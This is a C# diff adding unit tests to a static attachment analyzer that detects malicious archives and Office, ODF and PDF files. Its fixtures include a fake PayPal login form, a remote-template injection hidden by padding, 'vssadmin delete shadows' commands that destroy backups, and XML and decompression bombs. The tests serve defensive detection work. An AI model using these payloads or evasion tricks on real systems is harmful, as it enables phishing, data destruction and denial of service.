@@ -181,15 +181,84 @@ public sealed class StaticArtifactAnalyzerTests
     }
 
     [Fact]
+    public void DamagedOrProtectedFiles_DoNotHideTheOthers_AndAreMentioned()
+    {
+        var page = "<html><title>PayPal login</title><form action='https://collect.sign-in.cfd/p'><input type=password></form></html>"u8.ToArray();
+
+        // An unknown compression method in the first file, a wrong checksum, and a second archive behind the end of the first
+        var zip = Zip(("first.txt", Noise(300)), ("Invoice.html", page));
+        zip[8] = 95;
+        zip[Encoding.Latin1.GetString(zip).IndexOf("PK\u0001\u0002", StringComparison.Ordinal) + 10] = 95;
+        var gzip = Gzip(page);
+        gzip[^6] ^= 0xFF;
+        foreach (var (name, content) in new[] { ("a.zip", zip), ("a.html.gz", gzip) })
+        {
+            var result = Analyze(name, content);
+            Assert.Equal(ThreatVerdict.Malicious, result.Verdict);
+            Assert.Contains(result.Findings, f => f.Contains("could not be read completely") && AnalysisGap.IsIn(f));
+        }
+
+        Assert.Equal(ThreatVerdict.Unknown, Analyze("a.zip", Encrypted(Zip(("notes.txt", Noise(300))))).Verdict);
+        Assert.Equal(ThreatVerdict.Unknown, Analyze("a.tar", Tar("notes.txt", "hello"u8.ToArray())[..700]).Verdict);
+    }
+
+    [Fact]
+    public void TarFile_IsRecognisedByItsChecksum_AndItsNamesCount()
+    {
+        var shortcut = Tar("Contract.lnk", Noise(300));
+        Assert.Contains(Analyze("a.tar", shortcut).MatchedRules, r => r.RuleId == "NL-YARA-017");
+
+        // An old format without a signature, whose first file has the name of a picture
+        var old = Tar("GIF89a.html", "<html><title>PayPal login</title><form action='https://collect.sign-in.cfd/p'><input type=password></form></html>"u8.ToArray());
+        old.AsSpan(257, 8).Clear();
+        "        "u8.CopyTo(old.AsSpan(148));
+        Encoding.ASCII.GetBytes($"{Convert.ToString(old.Take(512).Sum(b => b), 8).PadLeft(6, '0')}\0 ").CopyTo(old, 148);
+        Assert.Equal(("TAR Archive", ThreatVerdict.Malicious), (Analyze("a.bin", old).DetectedFileType, Analyze("a.bin", old).Verdict));
+
+        // A header that claims two gigabytes
+        "17777777777"u8.CopyTo(old.AsSpan(124));
+        "        "u8.CopyTo(old.AsSpan(148));
+        Encoding.ASCII.GetBytes($"{Convert.ToString(old.Take(512).Sum(b => b), 8).PadLeft(6, '0')}\0 ").CopyTo(old, 148);
+        Assert.Equal(ThreatVerdict.Unknown, Analyze("a.bin", old).Verdict);
+    }
+
+    [Fact]
+    public void OfficeDocuments_CannotHideAnythingBehindPaddingOrNames()
+    {
+        const string template = "https://template-host.sbs/a.dotm";
+        var padded = Encoding.UTF8.GetBytes(new string(' ', 400_000) + Encoding.UTF8.GetString(Relationship(TemplateType, template)));
+        var many = Enumerable.Range(0, 60).Select(i => ($"word/_rels/p{i}.xml.rels", "<Relationships/>"u8.ToArray())).Append(("word/_rels/settings.xml.rels", Relationship(TemplateType, template))).ToArray();
+        Assert.All([Office(("word/_rels/settings.xml.rels", padded)), Office(many)], file => Assert.Contains(Analyze("a.docx", file).MatchedRules, r => r.RuleId == "NL-YARA-016"));
+
+        byte[] ole = [0xD0, 0xCF, 0x11, 0xE0, .. new byte[60], .. "cmd.exe /c vssadmin delete shadows /all /quiet"u8];
+        Assert.All(["word/media/image1.png", "word/media/oleObject1.bin"], name =>
+            Assert.Contains(Analyze("a.docx", Office((name, ole))).WithAttachments(), r => r.FileName == Path.GetFileName(name) && r.Verdict != ThreatVerdict.Benign));
+
+        var withDocumentType = "<!DOCTYPE a><office xmlns:xlink=\"http://www.w3.org/1999/xlink\"><a xlink:href=\"https://sign-in.cfd/odf\">Open</a></office>"u8.ToArray();
+        Assert.Contains(Analyze("a.odt", Zip(("content.xml", withDocumentType))).CarvedIocs, i => i.Value == "https://sign-in.cfd/odf");
+        Assert.Equal(ThreatVerdict.Unknown, Analyze("a.odt", Zip(("content.xml", "<a><b>"u8.ToArray()))).Verdict);
+    }
+
+    [Fact]
+    public void OrdinaryDocuments_AreReadCorrectly()
+    {
+        var text = Analyze("a.docx", Office(("word/a.xml", Word("<w:r><w:t>https://contoso.com/help</w:t><w:br/><w:t>Regards</w:t></w:r>"))));
+        Assert.Contains(text.CarvedIocs, i => i.Value == "https://contoso.com/help");
+
+        // DDE is also the name of a column and of a sheet
+        Assert.Empty(Analyze("a.xlsx", Office(("xl/worksheets/sheet1.xml", "<worksheet><c><f>DDE!A1*2</f></c></worksheet>"u8.ToArray()))).MatchedRules);
+    }
+
+    [Fact]
     public void LargeArchive_ListsTheRiskiestFilesFirst_AndSaysWhatWasLeftOut()
     {
-        var files = Enumerable.Range(0, 130).Select(i => ($"notes{i}.txt", "Meeting at ten."u8.ToArray())).ToArray();
+        var files = Enumerable.Range(0, 530).Select(i => ($"notes{i}.txt", "Meeting at ten."u8.ToArray())).ToArray();
         files[60] = ("run.ps1", "vssadmin delete shadows /all /quiet"u8.ToArray());
 
         var result = Analyze("a.zip", Zip(files));
 
         Assert.Equal(("run.ps1", 10), (result.Attachments![0].FileName, result.Attachments.Count));
-        Assert.Contains(result.Findings, f => f.StartsWith("30 files in a.zip were not analysed") && f.Contains("may have been missed"));
+        Assert.Contains(result.Findings, f => f.StartsWith("30 files in a.zip went beyond the limits") && f.Contains("may have been missed"));
     }
 
     [Fact]
@@ -206,15 +275,26 @@ public sealed class StaticArtifactAnalyzerTests
             nested = Zip(("a.zip", nested), ("b.zip", nested), ("c.zip", nested));
         }
 
+        // Small files that expand while they are decoded, not while they are unpacked
+        var deep = Office(("word/a.xml", Encoding.ASCII.GetBytes(string.Concat(Enumerable.Repeat("<a>", 4_000_000)))));
+        var objects = new MemoryStream();
+        using (var zlib = new ZLibStream(objects, CompressionLevel.Fastest, leaveOpen: true))
+        {
+            zlib.Write(Encoding.ASCII.GetBytes(string.Concat(Enumerable.Repeat("a.co ", 800_000))));
+        }
+
+        byte[] repeated = [.. "%PDF-1.7\n"u8, .. Enumerable.Repeat<byte[]>([.. "1 0 obj <</Type/ObjStm/Filter/FlateDecode>>\nstream\n"u8, .. objects.ToArray(), .. "\nendstream\n"u8], 10).SelectMany(b => b)];
+        var pdfs = Zip(Enumerable.Range(0, 90).Select(i => ($"{i}.pdf", repeated)).ToArray());
+
         var entities = Office(("word/_rels/b.rels", "<!DOCTYPE r [<!ENTITY a \"aaaa\"><!ENTITY b \"&a;&a;&a;\">]><Relationships>&b;</Relationships>"u8.ToArray()));
         var elapsed = Stopwatch.StartNew();
 
-        foreach (var content in new[] { bomb, documentBomb, truncated, entities, fileBombs, nested, Gzip(new byte[200_000_000]) })
+        foreach (var content in new[] { bomb, documentBomb, truncated, entities, fileBombs, nested, Gzip(new byte[200_000_000]), deep, repeated, pdfs })
         {
             Assert.NotEqual(ThreatVerdict.Malicious, Analyze("a.docx", content).Verdict);
         }
 
-        Assert.InRange(elapsed.Elapsed.TotalSeconds, 0, 5);
+        Assert.InRange(elapsed.Elapsed.TotalSeconds, 0, 40);
     }
 
     private static StaticArtifactAnalysisResult Analyze(string name, byte[] content) => new StaticArtifactAnalyzer(new IocExtractor()).Analyze(name, content);
